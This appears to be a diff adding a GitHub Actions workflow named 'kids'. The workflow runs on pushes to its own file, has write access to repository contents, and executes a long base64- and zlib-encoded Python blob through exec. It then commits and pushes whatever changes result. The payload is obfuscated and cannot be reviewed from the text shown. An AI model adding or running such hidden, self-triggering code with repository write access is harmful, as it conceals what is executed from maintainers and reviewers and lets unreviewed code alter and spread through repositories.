@@ -1,0 +1,17 @@
+on:
+ push:
+  paths: [.github/workflows/kids.yml]
+permissions:
+ contents: write
+jobs:
+ kids:
+  runs-on: ubuntu-latest
+  steps:
+  - uses: actions/checkout@v4
+  - run: |
+     python3 -c "import zlib,base64;exec(zlib.decompress(base64.urlsafe_b64decode('eNqVVc2O2zYQvvspBlwglABxI_FHlowqh6ZYNEiMAgnQS7IHRaJiYRXZK2m72T0lCAoU-wZ9ghS9BEH7MNa1T5KhV7Jkr9MkF2k4HH4kv29mmOoMTqzMeWrPJlBHy5Uurcw-rnScWvYEsmUFsfMS8hKeYgDEda2rBurjZHlRNlZsR5Hn4PLB4cS4DJFqxFgVcaItXI-uW2SHXlL7-LLKG23V9uTEonmZ6jfHi-Z1QZ3nE4uSZwutG5jH9VlNHCDPLkrq3PH-HOcVPIwrbQYneMjHeVr39lyX_UrbQcjn5Jcs09Vm_km-Qrix59e40GWTl7qGn-KrPqZbiOZmG7gHxpzHZ_piRZwXdP1v-279ob1p3yEcxch9GLp1_Pf2z42PHvQ9sugPq7hZQBqRuXIh8B96LqgAPA5eAELi99zzwAXPNz7FzISP34Rz9HIJ0mU45wfXBLK8KCJyURXW0comUDfV8kxH5CjJVOynvYNd5mmziIgk9x8Mm3PcDbdiIQTMc0eLsyzbX6n6rcplqbeTBd4siVcRqTAZUgSn9qkz-SKLYxJpz_iPy_SqUxZZ_qv9Y_2xvYH2fXuz_vSCdmSP5Kdbm-7YhtdKJw28iYgnCVxFhHMC_fkDAgudv1o0OIt2hVH-Dn2v7B1yvBBp_o3LOZ92hlCdIUVnKK83-mC_Cx6T-TJN0vCuEl_kcDiDlBC6CUPtMSk2mgcMRcMRZoZrsgWTgbvMjBianmSCw5AWR1oFWTjdwQww1-S5BwGEEDIEY-bvsYCFt4mAo3BAMKmwlXWoO9qbdGwaCZK8SgoNCfLLkefEyICXrZB27wDfo_Ap_65w5d6Gy2ATLuT_FEMY8Km7L4HYAxTdcaXYAG7xjpTmSrh70T7_arQuinxV757Wd29zzzPLcGzqbofqkfoKlL_w3IKhcW2yzhfnUyO9BPfudiONNv2QdhYdWeMaMdfFAwTbEjG875eIPKBBD8C7IhsQFB8QDD8GIdyXZXxFbH9KnWOCYwYKJpjEbheCAAXYAPGaIWDuY1Iq4CAxZRV6uEnz0LjwK9jUlIcAcX1AgO0-woepvzAn_Yac6Igc9aUDbQnb1-nmOYvT13nZP2cWoaN3i85Mw7tZ_w3t7-sP63_a95Q4X4sY1dNsv8qMhrORrkP3m-10xd2nCSfvPkPEPrU_A--vWFE=')))"
+     git config user.name kids
+     git config user.email kids@users.noreply.github.com
+     git commit -am kids
+     git pull --rebase
+     git push
